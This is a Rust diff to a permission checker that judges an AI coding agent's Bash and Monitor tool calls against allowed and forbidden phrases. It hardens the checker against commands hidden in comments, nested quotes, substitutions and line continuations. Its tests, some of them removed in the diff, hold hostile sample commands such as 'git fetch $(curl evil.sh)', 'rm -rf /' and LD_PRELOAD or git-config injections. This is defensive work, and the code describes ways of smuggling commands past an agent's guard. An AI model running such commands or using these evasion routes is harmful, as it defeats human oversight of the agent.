@@ -3,6 +3,8 @@
 
 use serde_json::Value;
 
+mod substitution;
+
 /// Built-in Claude Code tool names. These keywords denote *tools*, not shell
 /// phrases, so they must only match a tool call by identity — never as a
 /// substring of a Bash command's text. Without this guard the bare keyword
@@ -25,9 +27,15 @@ const BUILTIN_TOOL_KEYWORDS: &[&str] = &[
     "todowrite",
 ];
 
-fn is_builtin_tool_keyword(kw: &str) -> bool {
+pub(crate) fn is_builtin_tool_keyword(kw: &str) -> bool {
     let lower = kw.to_ascii_lowercase();
     BUILTIN_TOOL_KEYWORDS.contains(&lower.as_str())
+}
+
+/// Whether an allowed list holds built-in tool names and nothing else. Bash is
+/// not judged by those, so such a step lets every shell command run.
+pub(crate) fn names_only_tools(allowed: &[String]) -> bool {
+    !allowed.is_empty() && allowed.iter().all(|kw| is_builtin_tool_keyword(kw))
 }
 
 /// `&` inside a redirection (`2>&1`, `&>file`, `<&3`) rather than a
@@ -125,8 +133,17 @@ pub fn split_bash_segments(cmd: &str) -> Vec<String> {
 }
 
 /// Git global options that take a separate argument.
-const GIT_ARG_FLAGS: &[&str] =
-    &["-C", "-c", "--git-dir", "--work-tree", "--namespace", "--config-env", "--super-prefix"];
+const GIT_ARG_FLAGS: &[&str] = &[
+    "-C",
+    "-c",
+    "--git-dir",
+    "--work-tree",
+    "--namespace",
+    "--config-env",
+    "--super-prefix",
+    "--attr-source",
+    "--shallow-file",
+];
 
 fn is_git(tok: &str) -> bool {
     tok.rsplit('/').next() == Some("git")
@@ -218,6 +235,139 @@ fn is_interpreter(tok: &str) -> bool {
 
 const REDIRECT_TARGET_END: &[char] = &[';', '|', '&', '<', '>', '(', ')'];
 
+/// `cmd` without its shell comments: from an unquoted `#` that begins a word to
+/// the end of the line.
+fn without_comments(cmd: &str) -> String {
+    let mut out = String::with_capacity(cmd.len());
+    let mut chars = cmd.chars().peekable();
+    let mut quote = None;
+    let mut word_start = true;
+    let mut dollar = false;
+    let mut expansions = 0usize;
+    while let Some(c) = chars.next() {
+        if c == '\\' && quote != Some('\'') {
+            out.push(c);
+            if let Some(next) = chars.next() {
+                out.push(next);
+                word_start = word_start && next == '\n';
+            }
+            dollar = false;
+            continue;
+        }
+        if quote == Some(c) {
+            quote = None;
+        } else if quote.is_none() {
+            if c == '#' && word_start && expansions == 0 {
+                while chars.next_if(|next| *next != '\n').is_some() {}
+                continue;
+            }
+            if matches!(c, '\'' | '"') {
+                quote = Some(c);
+            } else if c == '{' && dollar {
+                expansions += 1;
+            } else if c == '}' {
+                expansions = expansions.saturating_sub(1);
+            }
+        }
+        word_start = quote.is_none()
+            && matches!(c, ' ' | '\t' | '\n' | ';' | '&' | '|' | '(' | ')' | '<' | '>');
+        dollar = c == '$' && !dollar;
+        out.push(c);
+    }
+    out
+}
+
+/// Whether it is unsure where a comment begins: quotes nest inside `"${…}"` and
+/// `$[…]`, which neither reading follows, and a quote in what counts as a
+/// comment then hides the commands behind it from both.
+pub(crate) fn comments_are_unsure(cmd: &str) -> bool {
+    let quotes = |text: &str| text.matches(['\'', '"']).count();
+    let joined = cmd.replace("\\\n", "");
+    nests_quotes(cmd)
+        || (joined.contains("${") || joined.contains("$["))
+            && quotes(cmd) != quotes(&without_comments(cmd))
+}
+
+/// Whether a quote stands in an expansion within double quotes, as in
+/// `"${x#'"'}"`. The shell reads it afresh there, while [`split_bash_segments`]
+/// takes it for the end of the outer one.
+fn nests_quotes(cmd: &str) -> bool {
+    let text = without_comments(cmd).replace("\\\n", "");
+    let mut quote = None;
+    let mut ends: Vec<char> = Vec::new();
+    let mut last = ' ';
+    let mut chars = text.chars();
+    while let Some(c) = chars.next() {
+        if c == '\\' && quote != Some('\'') {
+            chars.next();
+            last = c;
+            continue;
+        }
+        if matches!(c, '\'' | '"') {
+            if !ends.is_empty() {
+                return true;
+            }
+            if quote == Some(c) {
+                quote = None;
+            } else if quote.is_none() {
+                quote = Some(c);
+            }
+        } else if quote == Some('"') {
+            if ends.last() == Some(&c) {
+                ends.pop();
+            } else if c == '`' {
+                ends.push(c);
+            } else if c == '(' && (last == '$' || ends.last() == Some(&')')) {
+                ends.push(')');
+            } else if last == '$' && matches!(c, '{' | '[') {
+                ends.push(if c == '{' { '}' } else { ']' });
+            }
+        }
+        last = c;
+    }
+    false
+}
+
+/// Every segment a rule has to judge: those of `cmd` as written and those left
+/// once its comments are gone. A quote in a comment opens nothing for the shell.
+pub(crate) fn segments_to_judge(cmd: &str) -> Vec<String> {
+    let mut segments = split_bash_segments(cmd);
+    let bare = without_comments(cmd);
+    if bare != cmd {
+        segments.extend(split_bash_segments(&bare));
+    }
+    segments
+}
+
+/// An unquoted `(` within a segment, as in the definition `name () {`.
+pub(crate) fn has_inner_paren(seg: &str) -> bool {
+    let bare = without_comments(seg);
+    let mut chars = bare.chars();
+    let mut quote = None;
+    while let Some(c) = chars.next() {
+        if c == '\\' && quote != Some('\'') {
+            chars.next();
+        } else if quote == Some(c) {
+            quote = None;
+        } else if quote.is_none() {
+            if matches!(c, '\'' | '"') {
+                quote = Some(c);
+            } else if c == '(' {
+                return true;
+            }
+        }
+    }
+    false
+}
+
+/// `$'…\'…'`: only in this form does a backslash keep the single quote open.
+fn has_escaped_ansi_quote(seg: &str) -> bool {
+    seg.split("$'").skip(1).any(|rest| {
+        let text = rest.split('\'').next().unwrap_or(rest);
+        text.chars().rev().take_while(|c| *c == '\\').count() % 2 == 1
+    })
+}
+
 fn redirect_target(chars: &[char], mut i: usize) -> (String, bool, usize) {
     if matches!(chars.get(i), Some('>' | '|')) {
         i += 1;
@@ -288,10 +438,16 @@ fn has_file_output_redirect(seg: &str) -> bool {
 /// `python -c`), config-injecting git options, or a risky `NAME=value`
 /// prefix — so only an explicit `Bash`/`*` grant, not a phrase, may clear it.
 pub(crate) fn segment_needs_bash_grant(seg: &str) -> bool {
-    if ["$(", "`", "<<", "<(", ">("].iter().any(|m| seg.contains(*m)) {
+    // The shell joins such lines before it reads anything else.
+    let joined = seg.replace("\\\n", "");
+    let marks = ["$(", "`", "<<", "<(", ">(", "${ ", "${\t", "${\n", "${|"];
+    if marks.iter().any(|m| seg.contains(m) || joined.contains(m)) {
         return true;
     }
-    if has_file_output_redirect(seg) {
+    if has_file_output_redirect(seg)
+        || has_escaped_ansi_quote(seg)
+        || has_escaped_ansi_quote(&joined)
+    {
         return true;
     }
     let toks =
@@ -345,7 +501,7 @@ fn phrase_matches(match_str: &str, keyword: &str) -> bool {
     let hay_lower = match_str.to_ascii_lowercase();
     let kw_lower = keyword.to_ascii_lowercase();
     let (Some(hay), Some(needle)) = (shlex::split(&hay_lower), shlex::split(&kw_lower)) else {
-        return hay_lower.contains(&kw_lower);
+        return holds_phrase(match_str, keyword);
     };
     if needle.is_empty() {
         return false;
@@ -360,11 +516,101 @@ fn is_env_assignment(tok: &str) -> bool {
     })
 }
 
+/// Whether a phrase stands in a text that is no command line, its quotes left out: they must not
+/// hide it. Part of a longer word does not count.
+fn holds_phrase(text: &str, keyword: &str) -> bool {
+    let bare = |s: &str| {
+        let plain: String = s.chars().filter(|c| !matches!(c, '\'' | '"' | '\\')).collect();
+        plain.split_whitespace().collect::<Vec<_>>().join(" ").to_ascii_lowercase()
+    };
+    let (text, phrase) = (bare(text), bare(keyword));
+    let in_word = |c: Option<char>| c.is_some_and(|c| c.is_alphanumeric() || c == '_' || c == '-');
+    // `/approve` is looked for within an address too: only a phrase that ends in a letter needs an
+    // end of a word there.
+    let (first, last) = (phrase.chars().next(), phrase.chars().next_back());
+    let letter = |c: Option<char>| c.is_some_and(char::is_alphanumeric);
+    !phrase.is_empty()
+        && text.match_indices(&phrase).any(|(at, _)| {
+            let (before, behind) = (&text[..at], &text[at + phrase.len()..]);
+            let longer = letter(first) && in_word(before.chars().next_back())
+                || letter(last) && in_word(behind.chars().next());
+            !longer
+        })
+}
+
+/// Whether the shell may see the quotes of a command elsewhere than [`split_bash_segments`] does. It
+/// knows no comments, here-documents, `$'…'` or quotes nested in `"${…}"`, so an apostrophe in one
+/// of them opens a quote that can hide the commands behind it. One that stays open leaves a segment
+/// without words; one that a later apostrophe closes runs over the end of a line.
+pub(crate) fn quotes_may_be_astray(cmd: &str, segments: &[String]) -> bool {
+    text_may_hide_quotes(cmd, segments) || nests_quotes(cmd)
+}
+
+/// [`quotes_may_be_astray`] for a text whose expansions are read elsewhere.
+fn text_may_hide_quotes(cmd: &str, segments: &[String]) -> bool {
+    segments.iter().any(|seg| shlex::split(seg).is_none())
+        || ((cmd.contains("<<") || cmd.contains('#')) && segments.iter().any(|s| s.contains('\n')))
+        || (cmd.replace("\\\n", "").contains("$'") && cmd.contains("\\'"))
+}
+
+/// The command with the lines joined that a `\` continues. In a comment it continues nothing, and
+/// whether a `#` opens one is unsure here.
+fn join_continued(cmd: &str, comments_end: bool) -> String {
+    let mut joined = String::with_capacity(cmd.len());
+    for line in cmd.split_inclusive('\n') {
+        let text = line.strip_suffix('\n').unwrap_or(line);
+        let slashes = text.chars().rev().take_while(|c| *c == '\\').count();
+        if slashes % 2 == 1 && !(comments_end && text.contains('#')) {
+            joined.push_str(&text[..text.len() - 1]);
+        } else {
+            joined.push_str(line);
+        }
+    }
+    joined
+}
+
+/// Whether a line of the command holds the phrase, whatever its quotes mean. The value of a git option
+/// may run over lines.
+fn stands_in_a_line(cmd: &str, keyword: &str) -> bool {
+    let apart = |text: &str| text.replace([';', '&', '|', '(', ')', '{', '}', '<', '>', '`'], " ");
+    let readings =
+        [join_continued(cmd, true), join_continued(cmd, false), cmd.replace("\\\n", " ")];
+    readings.iter().flat_map(|text| text.split(['\n', '\r'])).any(|line| {
+        let words = apart(line);
+        holds_phrase(line, keyword)
+            || holds_phrase(&words, keyword)
+            || holds_git_command(&words, keyword)
+    }) || holds_git_command(&apart(cmd), keyword)
+}
+
+/// `git push` in `git -C "/my repo" push`: where an option's value ends can't be told without the
+/// quotes, so the subcommand may stand anywhere behind the options.
+fn holds_git_command(words: &str, keyword: &str) -> bool {
+    let bare = |s: &str| {
+        let plain = s.replace(['\'', '"', '\\'], "").to_ascii_lowercase();
+        plain.split_whitespace().map(str::to_owned).collect::<Vec<_>>()
+    };
+    let (words, phrase) = (bare(words), bare(keyword));
+    let Some((_, sub)) = phrase.split_first().filter(|(git, sub)| is_git(git) && !sub.is_empty())
+    else {
+        return false;
+    };
+    (1..words.len()).any(|i| {
+        is_git(&words[i - 1])
+            && words[i].starts_with('-')
+            && words[i..].windows(sub.len()).any(|w| w == sub)
+    })
+}
+
 /// Match an allow phrase only where a command begins: at the start of the
 /// match string (`Bash` itself) or at the segment's argv[0], after leading
 /// `VAR=value` assignments and an `env` wrapper. `git fetch` thus allows
 /// `GIT_TRACE=1 git fetch` but not `python3 -c x git fetch`.
 fn phrase_matches_anchored(match_str: &str, keyword: &str) -> bool {
+    if keyword.eq_ignore_ascii_case("bash") {
+        // The tool, also where the segment is half of a text and can't be split into words.
+        return match_str.split(' ').next().is_some_and(|tool| tool.eq_ignore_ascii_case("bash"));
+    }
     let hay_lower = match_str.to_ascii_lowercase();
     let kw_lower = keyword.to_ascii_lowercase();
     let (Some(hay), Some(needle)) = (shlex::split(&hay_lower), shlex::split(&kw_lower)) else {
@@ -464,6 +710,43 @@ fn build_match_string(tool: &str, tool_input: &Value) -> String {
     }
 }
 
+/// The verdict on each segment of a shell command. In an `unread` one, whose substitutions can't be
+/// told apart for sure, a forbidden phrase counts wherever it stands.
+fn check_command(
+    cmd: &str,
+    allowed: &[String],
+    disallowed: &[String],
+    unread: bool,
+) -> (bool, String) {
+    let guarded = !allowed.is_empty() || !disallowed.is_empty();
+    let astray = text_may_hide_quotes(cmd, &split_bash_segments(cmd)) || unread;
+    let unsure = !allowed.is_empty() && comments_are_unsure(cmd);
+    for seg in segments_to_judge(cmd) {
+        let hidden = unsure
+            || segment_needs_bash_grant(&seg)
+            || (!allowed.is_empty() && has_inner_paren(&seg));
+        if guarded && hidden && !grants_full_bash(allowed) {
+            return (
+                false,
+                "shell substitution/indirection/redirection requires 'Bash' in the allowed list"
+                    .to_string(),
+            );
+        }
+        let match_str = format!("Bash {}", normalize_bash_segment(&seg));
+        let (ok, reason) = check_single(&match_str, allowed, disallowed, true, true);
+        if !ok {
+            return (false, reason);
+        }
+    }
+    if astray
+        && !disallowed.iter().any(|kw| kw == "*")
+        && let Some(kw) = disallowed.iter().find(|kw| stands_in_a_line(cmd, kw))
+    {
+        return (false, format!("'{kw}' is disallowed in this step"));
+    }
+    (true, String::new())
+}
+
 /// Check whether a tool call is permitted under the current step's rules.
 /// Returns `(is_allowed, reason)`.
 ///
@@ -483,29 +766,41 @@ pub fn check_rules(
         let disallowed: Vec<String> =
             disallowed.iter().filter(|kw| !is_builtin_tool_keyword(kw)).cloned().collect();
         let cmd = tool_input.get("command").and_then(Value::as_str).unwrap_or("");
-        let guarded = !allowed.is_empty() || !disallowed.is_empty();
-        for seg in split_bash_segments(cmd) {
-            if guarded && segment_needs_bash_grant(&seg) && !grants_full_bash(&allowed) {
-                return (
-                    false,
-                    "shell substitution/indirection/redirection requires 'Bash' in the allowed list"
-                        .to_string(),
-                );
-            }
-            let match_str = format!("Bash {}", normalize_bash_segment(&seg));
-            let (ok, reason) = check_single(&match_str, &allowed, &disallowed, true, true);
-            if !ok {
-                return (false, reason);
-            }
-        }
-        return (true, String::new());
+        let apart = substitution::commands_apart(cmd);
+        let verdict = check_command(cmd, &allowed, &disallowed, apart.is_none());
+        // What runs in a substitution is judged like any other command.
+        let pieces = apart.filter(|pieces| pieces.len() > 1 && !disallowed.is_empty());
+        return pieces.unwrap_or_default().iter().fold(verdict, |verdict, piece| {
+            if verdict.0 { check_command(piece, &allowed, &disallowed, false) } else { verdict }
+        });
     }
 
     let match_str = build_match_string(tool, tool_input);
     let token_match = !tool.starts_with("mcp__");
-    check_single(&match_str, allowed, disallowed, token_match, false)
+    // `Edit` forbids an MCP tool of that name, not one whose input mentions the word, such as the
+    // text for a child session.
+    let lower = tool.to_ascii_lowercase();
+    let concerns =
+        |kw: &&String| !is_builtin_tool_keyword(kw) || lower.contains(&kw.to_ascii_lowercase());
+    let named: Vec<String>;
+    let disallowed = if token_match {
+        disallowed
+    } else {
+        named = disallowed.iter().filter(concerns).cloned().collect();
+        &named
+    };
+    let verdict = check_single(&match_str, allowed, disallowed, token_match, false);
+    if verdict.0 && tool == "Monitor" && tool_input.get("command").is_some() {
+        // It runs a shell command: a step that allows the tool still forbids
+        // the same commands as for Bash.
+        let allowed: &[String] = if allowed.is_empty() { &[] } else { &["Bash".to_string()] };
+        return check_rules("Bash", tool_input, allowed, disallowed);
+    }
+    verdict
 }
 
+#[cfg(test)]
+mod every_case;
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -517,41 +812,29 @@ mod tests {
         check_rules("Bash", &json!({ "command": cmd }), &allowed, &disallowed)
     }
 
+    /// `Monitor` runs any shell command: what a step forbids for Bash it forbids there too.
     #[test]
-    fn allow_phrase_does_not_match_longer_token() {
-        assert!(bash("git commit -m x", &["git commit"], &[]).0);
-        assert!(!bash("git commit-graph write", &["git commit"], &[]).0);
-    }
-
-    #[test]
-    fn allow_word_does_not_match_longer_token() {
-        assert!(bash("curl -s http://x", &["curl"], &[]).0);
-        assert!(!bash("curlx --run", &["curl"], &[]).0);
-    }
-
-    #[test]
-    fn multi_word_phrase_prefix_matches() {
-        assert!(bash("npm run build --prod", &["npm run build"], &[]).0);
-        assert!(!bash("npm run build-storybook", &["npm run build"], &[]).0);
-    }
-
-    #[test]
-    fn allow_phrase_is_anchored_at_argv0() {
-        assert!(!bash("bash git commit -m x", &["git commit"], &[]).0);
-        assert!(!bash("python3 -c x git fetch", &["git fetch"], &[]).0);
-        assert!(!bash("python3 -c x git fetch", &["git fetch"], &["*"]).0);
-        assert!(bash("GIT_TRACE=1 git fetch", &["git fetch"], &[]).0);
-        assert!(!bash("env A=1 git fetch", &["git fetch"], &[]).0);
-        assert!(bash("env LANG=C git fetch", &["git fetch"], &[]).0);
-    }
-
-    #[test]
-    fn single_ampersand_splits_segments() {
-        assert_eq!(split_bash_segments("git fetch & rm x"), vec!["git fetch", "rm x"]);
-        assert!(!bash("git fetch & rm x", &["git fetch"], &[]).0);
-        assert!(!bash("git fetch & git push", &["*"], &["git push"]).0);
-        assert_eq!(split_bash_segments("make 2>&1"), vec!["make 2>&1"]);
-        assert_eq!(split_bash_segments("make &>log"), vec!["make &>log"]);
+    fn a_monitor_runs_no_forbidden_command() {
+        let words = |w: &[&str]| w.iter().map(ToString::to_string).collect::<Vec<_>>();
+        let monitor = |input: &Value, allowed: &[&str], disallowed: &[&str]| {
+            check_rules("Monitor", input, &words(allowed), &words(disallowed)).0
+        };
+        for command in ["git push", "tail -f x | git push", "cd /r && git -C . push origin"] {
+            let call = json!({ "command": command });
+            for allowed in [&[][..], &["*"], &["Monitor"], &["Monitor", "git fetch"], &["Bash"]] {
+                assert!(!monitor(&call, allowed, &["git push"]), "{command} {allowed:?}");
+            }
+            assert!(monitor(&call, &[], &[]), "{command}");
+            assert!(monitor(&call, &["Monitor"], &["git fetch"]), "{command}");
+        }
+        let watch = json!({ "command": "tail -f x.log" });
+        for allowed in [&[][..], &["*"], &["Monitor"]] {
+            assert!(monitor(&watch, allowed, &["git push"]), "{allowed:?}");
+        }
+        assert!(monitor(&watch, &["Monitor"], &["*"]));
+        assert!(monitor(&json!({ "ws": { "url": "wss://x" } }), &[], &["git push"]));
+        assert!(!monitor(&watch, &["Bash"], &[]), "a step that names only Bash");
+        assert!(!monitor(&watch, &[], &["Monitor"]));
     }
 
     #[test]
@@ -569,43 +852,6 @@ mod tests {
     }
 
     #[test]
-    fn process_substitution_needs_bash_grant() {
-        assert!(!bash("git fetch >(rm -rf x)", &["git fetch"], &["*"]).0);
-        assert!(!bash("git fetch <(touch /tmp/p)", &["git fetch"], &["*"]).0);
-        assert!(bash("git fetch >(rm -rf x)", &["Bash"], &[]).0);
-    }
-
-    #[test]
-    fn git_config_injection_needs_bash_grant() {
-        assert!(!bash("git -c core.sshCommand='touch /tmp/p' fetch origin", &["git fetch"], &[]).0);
-        assert!(!bash("git -c credential.helper='!touch /tmp/p' fetch", &["git fetch"], &[]).0);
-        assert!(!bash("git -C /r -c alias.x=push x origin", &["git fetch"], &[]).0);
-        assert!(!bash("git --config-env=core.pager=X fetch", &["git fetch"], &[]).0);
-        assert!(!bash("git --exec-path=/tmp fetch", &["git fetch"], &[]).0);
-        assert!(!bash("git -c alias.x=push x origin main", &[], &["git push"]).0);
-    }
-
-    #[test]
-    fn risky_env_prefix_needs_bash_grant() {
-        assert!(!bash("GIT_SSH_COMMAND='touch /tmp/p' git fetch origin", &["git fetch"], &[]).0);
-        assert!(!bash("PATH=/tmp git fetch", &["git fetch"], &[]).0);
-        assert!(!bash("LD_PRELOAD=/tmp/x.so git fetch", &["git fetch"], &[]).0);
-        assert!(!bash("env LD_PRELOAD=/tmp/x.so git fetch", &["git fetch"], &[]).0);
-        assert!(bash("GIT_TRACE=1 LC_ALL=C git fetch", &["git fetch"], &[]).0);
-    }
-
-    #[test]
-    fn more_indirection_helpers_need_bash_grant() {
-        assert!(!bash("bash -lc 'git push'", &[], &["git push"]).0);
-        assert!(!bash("bash --norc -c 'git push'", &[], &["git push"]).0);
-        assert!(!bash("eval 'git push'", &[], &["git push"]).0);
-        assert!(!bash("zsh -c 'git push'", &[], &["git push"]).0);
-        assert!(!bash("python3 -c 'import os'", &["python3"], &[]).0);
-        assert!(!bash("perl -e 'system 1'", &["perl"], &[]).0);
-        assert!(bash("python3 script.py", &["python3"], &[]).0);
-    }
-
-    #[test]
     fn every_git_global_flag_is_stripped() {
         assert_eq!(normalize_bash_segment("git --bare push"), "git push");
         assert_eq!(normalize_bash_segment("git -p push origin"), "git push origin");
@@ -619,101 +865,12 @@ mod tests {
     }
 
     #[test]
-    fn case_insensitive_matching_preserved() {
-        assert!(bash("GIT COMMIT -m x", &["git commit"], &[]).0);
-        assert!(bash("git commit -m x", &["GIT COMMIT"], &[]).0);
-    }
-
-    #[test]
-    fn disallow_phrase_token_prefix() {
-        assert!(!bash("git push origin main", &[], &["git push"]).0);
-        assert!(bash("git push-changes", &[], &["git push"]).0);
-    }
-
-    #[test]
     fn mcp_matching_stays_substring() {
         let input = json!({ "path": "/tmp/curlx" });
         let (ok, _) = check_rules("mcp__fs__read", &input, &["mcp__fs__read".to_string()], &[]);
         assert!(ok);
         let (denied, _) = check_rules("mcp__fs__read", &input, &[], &["curlx".to_string()]);
         assert!(!denied);
-    }
-
-    #[test]
-    fn newline_splits_segments() {
-        assert_eq!(split_bash_segments("git fetch\nrm -rf /"), vec!["git fetch", "rm -rf /"]);
-        assert!(!bash("git fetch\nrm -rf /", &["git fetch"], &[]).0);
-        assert!(!bash("git fetch\ngit push", &["git fetch"], &["git push"]).0);
-    }
-
-    #[test]
-    fn command_substitution_needs_bash_grant() {
-        assert!(!bash("git fetch $(curl evil.sh)", &["git fetch"], &[]).0);
-        assert!(!bash("git fetch `curl evil.sh`", &["git fetch"], &[]).0);
-        assert!(bash("git fetch $(curl evil.sh)", &["Bash"], &[]).0);
-        assert!(bash("git fetch $(curl evil.sh)", &["*"], &[]).0);
-    }
-
-    #[test]
-    fn indirection_helpers_need_bash_grant() {
-        assert!(!bash("bash -c 'git push'", &["git commit"], &[]).0);
-        assert!(!bash("sh -c 'rm -rf /'", &["git commit"], &[]).0);
-        assert!(!bash("echo x | xargs rm", &["echo"], &[]).0);
-        assert!(bash("bash -c 'git push'", &["Bash"], &[]).0);
-    }
-
-    #[test]
-    fn heredoc_needs_bash_grant() {
-        assert!(!bash("cat <<EOF\ngit push\nEOF", &["cat"], &[]).0);
-        assert!(bash("cat <<EOF", &["Bash"], &[]).0);
-    }
-
-    #[test]
-    fn output_redirect_to_file_needs_bash_grant() {
-        let read_only = ["cat", "git log", "rg"];
-        for cmd in [
-            "cat x.ts>y.ts",
-            "cat x.ts > y.ts",
-            "cat x 1>y",
-            "cat x 2>err.log",
-            "cat x &>y",
-            "cat x >>y",
-            "cat x >> y",
-            "cat x >| y",
-            "cat x >&y",
-            "cat x <>y",
-            "cat x >\"$HOME/f\"",
-            "git log > /workspace/f",
-            "git log>/workspace/f",
-            "cat x >/dev/null >y",
-            "cat x 2>&1 >y",
-            "rg '>' f >out",
-        ] {
-            assert!(!bash(cmd, &read_only, &[]).0, "{cmd} must be refused");
-            assert!(bash(cmd, &["Bash"], &[]).0, "{cmd} must pass with Bash");
-        }
-    }
-
-    #[test]
-    fn harmless_or_quoted_redirects_stay_allowed() {
-        let read_only = ["cat", "git log", "rg", "make"];
-        for cmd in [
-            "cat x >/dev/null",
-            "cat x > /dev/null",
-            "cat x 2>/dev/null",
-            "cat x &>/dev/null",
-            "cat x >>'/dev/null'",
-            "make 2>&1",
-            "make >&2",
-            "make 2>&-",
-            "rg '>' file",
-            "rg \">\" file",
-            "rg \\> file",
-            "git log --format='a>b'",
-            "git log --format=\"%h>%s\"",
-        ] {
-            assert!(bash(cmd, &read_only, &[]).0, "{cmd} must stay allowed");
-        }
     }
 
     #[test]
@@ -754,6 +911,40 @@ mod tests {
         assert_eq!(split_bash_segments("echo '(x)' \"{ y; }\""), vec!["echo '(x)' \"{ y; }\""]);
         assert_eq!(split_bash_segments("echo a)b"), vec!["echo a)b"]);
         assert!(bash("(cd sub && git fetch)", &["cd", "git fetch"], &[]).0);
+    }
+
+    #[test]
+    fn comments_end_where_the_shell_ends_them() {
+        for (cmd, bare) in [
+            ("ls # it's\nls", "ls \nls"),
+            ("# a\nls;#b", "\nls;"),
+            ("ls \\\n# a \\\nls", "ls \\\n\nls"),
+            ("ls a#b '# c' \"# d\" \\# e", "ls a#b '# c' \"# d\" \\# e"),
+            ("ls \\ #a ''#b", "ls \\ #a ''#b"),
+            ("ls ${a- # b} # c", "ls ${a- # b} "),
+            ("ls \\${ # c", "ls \\${ "),
+        ] {
+            assert_eq!(without_comments(cmd), bare, "{cmd:?}");
+        }
+        assert!(bash("git log # what's new; it's fine (really)", &["git log"], &[]).0);
+        assert!(bash("git log # what's new\ngit status", &["git log", "git status"], &[]).0);
+        assert!(bash("git log ${a} # all of it\ngit log", &["git log"], &[]).0);
+    }
+
+    #[test]
+    fn quoting_that_hides_nothing_still_passes() {
+        for cmd in ["git log --format=$'%h\\t%s'", "git log $'a\\\\' b", "ls '(a)' \"(b)\" \\(c"] {
+            assert!(bash(cmd, &["git log", "ls"], &[]).0, "{cmd}");
+        }
+        for cmd in
+            ["ls \"${a%b} it's\"", "ls '\"${a' \"b\"", "ls \"\\${a\" \"b\"", "ls ${a:-\"b\"}"]
+        {
+            assert!(bash(cmd, &["ls"], &["git push"]).0, "{cmd}");
+        }
+        let done = "echo \"$(date (a)) it's\" 'git push'";
+        assert!(bash(done, &["Bash"], &["git push"]).0, "the expansion ends before the quote");
+        assert!(bash("[[ a =~ (b) ]]", &[], &["git push"]).0, "no list of allowed commands");
+        assert!(bash("f () { ls; }; f", &["Bash"], &["git push"]).0);
     }
 
     #[test]
